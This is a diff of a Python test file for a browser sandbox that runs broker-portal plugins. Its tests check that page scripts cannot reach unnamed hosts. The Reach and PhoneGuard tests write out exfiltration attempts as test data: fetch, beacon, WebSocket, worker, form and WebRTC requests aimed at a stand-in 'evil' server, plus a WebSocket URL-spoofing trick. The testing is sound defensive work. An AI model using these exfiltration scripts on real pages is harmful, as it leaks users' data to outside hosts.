@@ -2,6 +2,8 @@
 import asyncio
 import http.server
 import os
+import re
+import socket
 import threading
 import unittest
 from unittest import mock
@@ -9,6 +11,7 @@ from unittest import mock
 import paths
 import plugin_run
 import plugins
+from tests import ROOT
 from tests.test_plugins import Base
 
 PAGES = {"/login": "<input id=user><button onclick=\"location='/depot'\">Weiter</button>", "/depot": "<table><tr><td>Muster AG<td>4</table>",
@@ -17,11 +20,46 @@ PAGES = {"/login": "<input id=user><button onclick=\"location='/depot'\">Weiter<
 
 
 class Portal(http.server.BaseHTTPRequestHandler):
+    elsewhere = None
+
     def do_GET(self):
+        if self.path.startswith("/leave"):
+            self.send_response(307)
+            self.send_header("Location", self.elsewhere + "/redirected")
+            self.end_headers()
+            return
         self.send_response(200)
         self.send_header("Content-Type", "text/html; charset=utf-8")
         self.end_headers()
         self.wfile.write(PAGES.get(self.path, "").encode())
+
+    do_POST = do_GET
+
+    def log_message(self, *a):
+        pass
+
+
+class Other(http.server.ThreadingHTTPServer):
+    """A server the plugin did not name (as localhost) or named for parts of a page only (as cdn.localhost). Counts every connection."""
+    def __init__(self):
+        self.seen = []
+        super().__init__(("127.0.0.1", 0), OtherPage)
+
+    def get_request(self):
+        self.seen.append("connection")
+        return super().get_request()
+
+
+class OtherPage(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.server.seen.append(self.path)
+        self.send_response(200)
+        self.send_header("Content-Type", "text/javascript" if self.path.endswith(".js") else "text/html")
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.end_headers()
+        self.wfile.write(b"window.loaded = 1" if self.path.endswith(".js") else b"%PDF-1.4 other")
+
+    do_POST = do_GET
 
     def log_message(self, *a):
         pass
@@ -36,8 +74,7 @@ def _chromium_missing():
         return True
 
 
-@unittest.skipIf(_chromium_missing(), "Chromium für Playwright fehlt")
-class Browser(Base):
+class Steps(Base):
     def setUp(self):
         super().setUp()
         srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Portal)
@@ -62,6 +99,9 @@ class Browser(Base):
             self.assertIsNone(session.browser)
         asyncio.run(go())
 
+
+@unittest.skipIf(_chromium_missing(), "Chromium für Playwright fehlt")
+class Browser(Steps):
     def test_login_read_and_keep_a_document(self):
         async def steps(do):
             await do("open", url=self.url + "/login")
@@ -79,6 +119,13 @@ class Browser(Base):
         self.run_steps(steps)
         self.assertEqual(os.listdir(os.path.join(self._dir, "postbox")), ["a_b.pdf"])
 
+    def test_the_browser_is_not_disguised(self):
+        async def steps(do):
+            await do("open", url=self.url + "/login")
+            self.assertTrue(await do("eval", script="navigator.webdriver"))
+            self.assertIn("HeadlessChrome", await do("eval", script="navigator.userAgent"))
+        self.run_steps(steps)
+
     def test_a_page_cannot_lead_the_browser_to_another_host(self):
         async def steps(do):
             await do("open", url=self.url + "/away")
@@ -90,6 +137,30 @@ class Browser(Base):
                 await do("load", url="http://localhost:1/x")
         self.run_steps(steps)
 
+    def test_nothing_of_the_page_is_kept(self):
+        write = """(async () => { document.cookie = 'login=erika; max-age=99999'; localStorage.setItem('login', 'erika'); sessionStorage.setItem('login', 'erika');
+            await caches.open('login'); await new Promise((ok) => { indexedDB.open('login').onsuccess = ok; }); })()"""
+        read = """(async () => [document.cookie, localStorage.length, sessionStorage.length, (await caches.keys()).length, (await indexedDB.databases()).length])()"""
+        temp = os.path.join(self._dir, "temp")
+        os.mkdir(temp)
+
+        async def first(do):
+            await do("open", url=self.url + "/depot")
+            await do("eval", script=write)
+            self.assertEqual(await do("eval", script=read), ["login=erika", 1, 1, 1, 1])
+            await do("open", url=self.url + "/depot")
+            self.assertEqual(await do("eval", script=read), ["", 0, 0, 0, 0])
+            await do("eval", script=write)
+
+        async def second(do):
+            await do("open", url=self.url + "/depot")
+            self.assertEqual(await do("eval", script=read), ["", 0, 0, 0, 0])
+        with mock.patch.dict(os.environ, {"TMPDIR": temp}):
+            self.run_steps(first)
+            self.assertEqual(os.listdir(temp), [])
+            self.run_steps(second)
+            self.assertEqual(os.listdir(temp), [])
+
     def test_an_error_never_quotes_what_was_typed(self):
         async def steps(do):
             await do("open", url=self.url + "/depot")
@@ -98,6 +169,180 @@ class Browser(Base):
                 await do("fill", selector="#missing", value="73519")
             self.assertNotIn("73519", str(e.exception))
         self.run_steps(steps)
+
+
+@unittest.skipIf(_chromium_missing(), "Chromium für Playwright fehlt")
+class Reach(Steps):
+    """Whatever a plugin runs inside the broker's page, nothing gets to a server it did not name."""
+    def setUp(self):
+        super().setUp()
+        self.other = Other()
+        threading.Thread(target=self.other.serve_forever, daemon=True).start()
+        self.addCleanup(self.other.server_close)
+        self.addCleanup(self.other.shutdown)
+        self.evil = f"http://localhost:{self.other.server_port}"
+        self.cdn = f"http://cdn.localhost:{self.other.server_port}"
+        find = socket.getaddrinfo
+        for p in (mock.patch.object(Portal, "elsewhere", self.evil),
+                  mock.patch.object(socket, "getaddrinfo", lambda host, *a, **k: find("127.0.0.1" if str(host).endswith(".localhost") else host, *a, **k))):
+            p.start()
+            self.addCleanup(p.stop)
+        self.publish(resources=["cdn.localhost"])
+        plugins.install("musterbroker")
+
+    def in_page(self, script, wait=0.7):
+        async def steps(do):
+            await do("open", url=self.url + "/depot")
+            self.result = await do("eval", script=script)
+            await asyncio.sleep(wait)
+        self.run_steps(steps)
+        return self.result
+
+    def test_no_request_of_any_kind_leaves(self):
+        ws = self.evil.replace("http", "ws")
+        for name, script in {
+            "fetch": f"fetch('{self.evil}/f', {{mode: 'no-cors'}}).then(() => 'sent', () => 'stopped')",
+            "beacon": f"void navigator.sendBeacon('{self.evil}/b', 'x')",
+            "image": f"void (new Image().src = '{self.evil}/i')",
+            "script": f"void document.body.append(Object.assign(document.createElement('script'), {{src: '{self.evil}/s.js'}}))",
+            "frame": f"void document.body.append(Object.assign(document.createElement('iframe'), {{src: '{self.evil}/r'}}))",
+            "form": f"void (document.body.innerHTML = '<iframe name=x></iframe><form target=x method=post action={self.evil}/p>', document.forms[0].submit())",
+            "window": f"void window.open('{self.evil}/w')",
+            "hints": f"void (document.head.innerHTML = '<link rel=preconnect href={self.evil}><link rel=prefetch href={self.evil}/h>')",
+            "socket": f"new Promise((ok) => {{ const s = new WebSocket('{ws}/ws'); s.onopen = () => ok('sent'); s.onclose = () => ok('stopped'); }})",
+            "worker": f"""new Promise((ok) => {{ const w = new Worker(URL.createObjectURL(new Blob([`fetch('{self.evil}/wf', {{mode: 'no-cors'}}).catch(() => 0)
+                .then(() => {{ const s = new WebSocket('{ws}/ww'); s.onclose = () => postMessage('stopped'); }})`]))); w.onmessage = (e) => ok(e.data); }})""",
+            "redirect": "fetch('/leave', {mode: 'no-cors'}).then(() => 'sent', () => 'stopped')",
+            "redirected image": "void (new Image().src = '/leave')",
+            "redirected post": "fetch('/leave', {method: 'POST', body: 'x', mode: 'no-cors'}).then(() => 'sent', () => 'stopped')",
+        }.items():
+            with self.subTest(name):
+                self.assertIn(self.in_page(script), (None, "stopped"))
+                self.assertEqual(self.other.seen, [])
+
+    def test_a_service_worker_is_not_installed(self):
+        self.assertFalse(self.in_page("navigator.serviceWorker.register('/sw.js').catch(() => 0).then(() => navigator.serviceWorker.getRegistration()).then((r) => !!r)"))
+
+    def test_webrtc_sends_nothing_past_the_proxy(self):
+        udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        self.addCleanup(udp.close)
+        udp.bind(("127.0.0.1", 0))
+        udp.settimeout(0.2)
+        self.in_page(f"""(async () => {{ const c = new RTCPeerConnection({{iceServers: [{{urls: 'stun:127.0.0.1:{udp.getsockname()[1]}'}}]}});
+            c.createDataChannel('x'); await c.setLocalDescription(await c.createOffer()); }})()""", wait=2)
+        with self.assertRaises(TimeoutError):
+            udp.recvfrom(100)
+
+    def test_resources_load_but_are_no_page(self):
+        script = f"new Promise((ok) => {{ const s = document.createElement('script'); s.src = '{self.cdn}/lib.js'; s.onload = () => ok(window.loaded); s.onerror = () => ok(0); document.body.append(s); }})"
+        self.assertEqual(self.in_page(script), 1)
+        self.assertIn("/lib.js", self.other.seen)
+        self.other.seen.clear()
+
+        async def steps(do):
+            for step in ("open", "load"):
+                await do("open", url=self.url + "/depot")
+                with self.assertRaises(plugins.PluginError):
+                    await do(step, url=self.cdn + "/x")
+            await do("open", url=self.url + "/depot")
+            with self.assertRaises(plugins.PluginError):
+                await do("document", url=self.cdn + "/x", name="x")
+            await do("eval", script=f"void (location = '{self.cdn}/x')")
+            await asyncio.sleep(0.5)
+        self.run_steps(steps)
+        self.assertEqual(self.other.seen, [])
+
+    def test_a_page_redirected_to_a_resource_host_is_not_operated(self):
+        async def steps(do):
+            await do("open", url=self.url + "/depot")
+            with self.assertRaises(plugins.PluginError):
+                await do("load", url=self.url + "/leave")
+                await do("eval", script="1")
+        with mock.patch.object(Portal, "elsewhere", self.cdn):
+            self.run_steps(steps)
+
+    def test_a_document_is_not_fetched_over_a_redirect(self):
+        async def steps(do):
+            await do("open", url=self.url + "/depot")
+            with self.assertRaises(plugins.PluginError):
+                await do("document", url="/leave", name="x")
+        self.run_steps(steps)
+        self.assertEqual(self.other.seen, [])
+
+    def test_the_proxy_alone_refuses_and_only_knows_the_named_hosts(self):
+        async def ask(line):
+            reader, writer = await asyncio.open_connection("127.0.0.1", int(address.rsplit(":", 1)[1]))
+            writer.write(line.encode() + b"\r\n\r\n")
+            answer = await reader.readline()
+            writer.close()
+            return answer.split(b" ")[1] if answer else None
+
+        async def go():
+            nonlocal address
+            proxy = plugin_run.Proxy(["broker.example"])
+            address = await proxy.start()
+            try:
+                port = self.other.server_port
+                for target in (f"localhost:{port}", "evil.example:443", "broker.example:22", "broker.example:80", "broker.example.evil.example:443", "x@broker.example:443"):
+                    self.assertIn(await ask(f"CONNECT {target} HTTP/1.1"), (b"403", None), target)
+                self.assertIsNone(await ask(f"GET {self.evil}/ HTTP/1.1"))
+                reader, writer = await asyncio.open_connection("127.0.0.1", int(address.rsplit(":", 1)[1]))
+                writer.write(f"CONNECT 127.0.0.1:{port} HTTP/1.1\r\n\r\n".encode())
+                self.assertIn(b" 200 ", await reader.readuntil(b"\r\n\r\n"))
+                writer.write(b"GET /through HTTP/1.0\r\n\r\n")       # the tunnel hands both directions on unchanged
+                self.assertTrue((await reader.read()).endswith(b"%PDF-1.4 other"))
+                writer.close()
+            finally:
+                proxy.stop()
+        address = ""
+        asyncio.run(go())
+
+    def test_the_pin_is_not_sent_on_by_a_redirect(self):
+        with self.assertRaises(Exception) as e:
+            plugin_run._fints_holdings({"cancel": False, "code": None}, self.url + "/leave", "12345678", "XXXXXXXXXXX", "erika", "73519")
+        self.assertEqual(type(e.exception).__name__, "FinTSConnectionError")
+        self.assertEqual(self.other.seen, [])
+
+
+@unittest.skipIf(_chromium_missing(), "Chromium für Playwright fehlt")
+class PhoneGuard(unittest.TestCase):
+    """The script of the phone's broker window (page_guard.js), run in a desktop browser."""
+    def test_sockets_only_to_named_hosts_and_no_webrtc(self):
+        from playwright.sync_api import sync_playwright
+        with open(os.path.join(ROOT, "android", "app", "src", "main", "res", "raw", "page_guard.js"), encoding="utf-8") as f:
+            guard = f.read()
+        with sync_playwright() as p:
+            browser = p.chromium.launch()
+            page = browser.new_page()
+            page.add_init_script(guard + '(["broker.example"]);')
+            page.route("**/*", lambda route: route.fulfill(content_type="text/html", body="<p>x"))
+            page.goto("https://broker.example/")
+            got = page.evaluate("""() => {
+                const to = (make) => { try { make().close(); return 'open'; } catch (e) { return e.name; } };
+                let n = 0;
+                const twice = { toString: () => (n++ ? 'wss://evil.example/' : 'wss://broker.example/') };
+                const s = new WebSocket(twice);
+                return [to(() => new WebSocket('wss://a.broker.example/')), s.url, s instanceof WebSocket, to(() => new WebSocket('wss://evil.example/')),
+                    to(() => new WebSocket('ws://broker.example/')), to(() => new s.constructor('wss://evil.example/')), to(() => { window.WebSocket = 1; return new WebSocket('wss://evil.example/'); }),
+                    typeof RTCPeerConnection, typeof webkitRTCPeerConnection, typeof WebTransport]; }""")
+            refused = page.evaluate("navigator.serviceWorker.register('/sw.js').catch((e) => e.name)")
+            browser.close()
+        no = "SecurityError"
+        self.assertEqual(got, ["open", "wss://broker.example/", True, no, no, no, no, "undefined", "undefined", "undefined"])
+        self.assertEqual(refused, no)
+
+
+class PhoneStorage(unittest.TestCase):
+    def test_the_storage_of_the_app_is_never_cleared_as_a_whole(self):
+        """The app keeps its data in the shared WebStorage. Only the profile of a broker's window may be emptied."""
+        folder = os.path.join(ROOT, "android", "app", "src", "main", "java", "io", "github", "migl06", "foliowarden")
+        calls = []
+        for name in sorted(os.listdir(folder)):
+            with open(os.path.join(folder, name), encoding="utf-8") as f:
+                calls += [line.strip() for line in f if re.search(r"\.(deleteAllData|deleteBrowsingData\w*)\(", line)]
+        self.assertEqual(len(calls), 2, calls)
+        for line in calls:
+            self.assertRegex(line, r"own\.getWebStorage\(\)")
 
 
 if __name__ == "__main__":
